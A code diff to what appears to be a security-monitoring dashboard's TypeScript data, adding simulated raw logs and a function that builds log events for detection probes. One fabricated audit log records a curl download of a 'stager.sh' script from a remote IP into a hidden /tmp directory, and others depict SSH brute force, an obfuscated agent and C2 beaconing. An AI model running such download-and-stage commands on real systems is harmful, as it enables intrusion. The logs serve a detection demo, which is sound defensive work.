@@ -967,6 +967,87 @@ export const INITIAL_PROBES: SecurityProbe[] = [
   },
 ];
 
+const DOMAIN_LOG_SOURCE: Record<ProbeDomain, LogEvent['source']> = {
+  nlp_logs: 'auditd',
+  entropy_auth: 'sshd',
+  dl_malware: 'kernel',
+  lstm_chains: 'kernel',
+  soar_governance: 'soar',
+};
+
+const DOMAIN_ENGINE_TAG: Record<ProbeDomain, string> = {
+  nlp_logs: 'NLP-Drain3',
+  entropy_auth: 'Entropy-Auth',
+  dl_malware: 'DL-Autoencoder',
+  lstm_chains: 'BiLSTM-Seq',
+  soar_governance: 'SOAR-HITL',
+};
+
+const SPECIFIC_PROBE_RAW_LOGS: Record<string, string> = {
+  'PRB-07':
+    'Dec  1 08:14:07 prod-ai-tissemsilt-01 auditd: EXECVE a0="curl" a1="-fsSL" a2="http://194.169.175.88/stager.sh" a3="-o/tmp/.sysd/init.sh" [PRB-07]',
+  'PRB-08':
+    'Dec  1 08:14:08 prod-ai-tissemsilt-01 sshd[48129]: error: maximum authentication attempts exceeded for root from 185.220.101.47 port 44918 ssh2 [PRB-08]',
+  'PRB-09':
+    'Dec  1 08:14:09 prod-ai-tissemsilt-01 sshd[48195]: Accepted password for svc_ml from 185.220.101.47 port 45011 ssh2 (dt_entropy=0.08 bits) [PRB-09]',
+  'PRB-15':
+    'type=EXECVE msg=audit(1733040868.904:924): a0="/tmp/.sysd/poly_agent" a1="--obfuscate=aes" entropy=7.84bits/B [PRB-15]',
+  'PRB-16':
+    'Dec  1 08:14:16 prod-ai-tissemsilt-01 kernel: [eBPF-probe] pid=48219 comm="kworker" exe="/tmp/.sysd/poly_agent" dst=194.169.175.88:8443 [PRB-16]',
+  'PRB-22':
+    'Dec  1 08:14:22 prod-ai-tissemsilt-01 kernel: [BiLSTM-Seq] Chain 3/3 matched: SSH brute-force -> svc_ml auth -> /tmp/.sysd staging [PRB-22]',
+  'PRB-23':
+    'Dec  1 08:14:23 prod-ai-tissemsilt-01 kernel: [BiLSTM-Seq] Outbound encrypted C2 beacon -> 194.169.175.88:8443 (period=30.0s ±0.02) [PRB-23]',
+  'PRB-29':
+    'Dec  1 08:14:29 prod-ai-tissemsilt-01 soar-hitl[2104]: [HITL Gate] Hold prod-ai-tissemsilt-01 quarantine awaiting analyst approval [PRB-29]',
+};
+
+export function buildProbeTestEvent(
+  probe: SecurityProbe,
+  seqIndex: number,
+  timestampOverride?: string
+): LogEvent {
+  const sec = String((seqIndex % 59) + 1).padStart(2, '0');
+  const timestamp = timestampOverride ?? `08:14:${sec}`;
+  const severity: LogEvent['severity'] =
+    probe.status === 'ACTIVE THREAT'
+      ? 'critical'
+      : probe.status === 'ANOMALY WATCH'
+        ? 'warn'
+        : probe.status === 'AI CONTAINED'
+          ? 'action'
+          : 'info';
+  const stage: LogEvent['stage'] =
+    probe.status === 'ACTIVE THREAT'
+      ? 'critical'
+      : probe.status === 'ANOMALY WATCH'
+        ? 'suspicious'
+        : probe.status === 'AI CONTAINED'
+          ? 'contained'
+          : 'nominal';
+
+  const defaultRawLog = `Dec  1 ${timestamp} prod-ai-tissemsilt-01 ${DOMAIN_LOG_SOURCE[probe.domain]}: [${DOMAIN_ENGINE_TAG[probe.domain]}] ${probe.id} target=${probe.target} score=${probe.score.toFixed(2)} status=${probe.status} [${probe.mitre}]`;
+
+  return {
+    id: `evt-${probe.id.toLowerCase()}-${seqIndex}`,
+    probeId: probe.id,
+    timestamp,
+    source: DOMAIN_LOG_SOURCE[probe.domain],
+    severity,
+    rawLog: SPECIFIC_PROBE_RAW_LOGS[probe.id] ?? defaultRawLog,
+    anomalyScore: probe.score,
+    stage,
+    mitreTags: [`${probe.id} · ${probe.mitre}`],
+    shapFeatures: probe.shapFeatures,
+    reasoning: probe.reasoning,
+    playbook: probe.playbook,
+  };
+}
+
+export const PROBE_SWEEP_LOGS: LogEvent[] = INITIAL_PROBES.map((probe, idx) =>
+  buildProbeTestEvent(probe, idx)
+);
+
 export const SCENARIO_TARGET_PROBES: Record<AttackScenarioId, string[]> = {
   ssh_polymorphic: ['PRB-07', 'PRB-08', 'PRB-09', 'PRB-10', 'PRB-15', 'PRB-16', 'PRB-22', 'PRB-23'],
   dns_c2: ['PRB-04', 'PRB-23', 'PRB-25', 'PRB-26'],
@@ -977,6 +1058,7 @@ export const SCENARIO_STREAM_LOGS: Record<AttackScenarioId, LogEvent[]> = {
   ssh_polymorphic: [
     {
       id: 'sc-ssh-1',
+      probeId: 'PRB-08',
       timestamp: '08:15:01',
       source: 'sshd',
       severity: 'warn',
@@ -991,6 +1073,7 @@ export const SCENARIO_STREAM_LOGS: Record<AttackScenarioId, LogEvent[]> = {
     },
     {
       id: 'sc-ssh-2',
+      probeId: 'PRB-15',
       timestamp: '08:15:03',
       source: 'auditd',
       severity: 'critical',
@@ -1007,6 +1090,7 @@ export const SCENARIO_STREAM_LOGS: Record<AttackScenarioId, LogEvent[]> = {
   dns_c2: [
     {
       id: 'sc-dns-1',
+      probeId: 'PRB-04',
       timestamp: '08:15:10',
       source: 'kernel',
       severity: 'warn',
@@ -1026,6 +1110,7 @@ export const SCENARIO_STREAM_LOGS: Record<AttackScenarioId, LogEvent[]> = {
     },
     {
       id: 'sc-dns-2',
+      probeId: 'PRB-23',
       timestamp: '08:15:12',
       source: 'kernel',
       severity: 'critical',
@@ -1055,6 +1140,7 @@ export const SCENARIO_STREAM_LOGS: Record<AttackScenarioId, LogEvent[]> = {
   priv_esc: [
     {
       id: 'sc-priv-1',
+      probeId: 'PRB-03',
       timestamp: '08:15:20',
       source: 'auditd',
       severity: 'warn',
@@ -1074,6 +1160,7 @@ export const SCENARIO_STREAM_LOGS: Record<AttackScenarioId, LogEvent[]> = {
     },
     {
       id: 'sc-priv-2',
+      probeId: 'PRB-19',
       timestamp: '08:15:23',
       source: 'kernel',
       severity: 'critical',
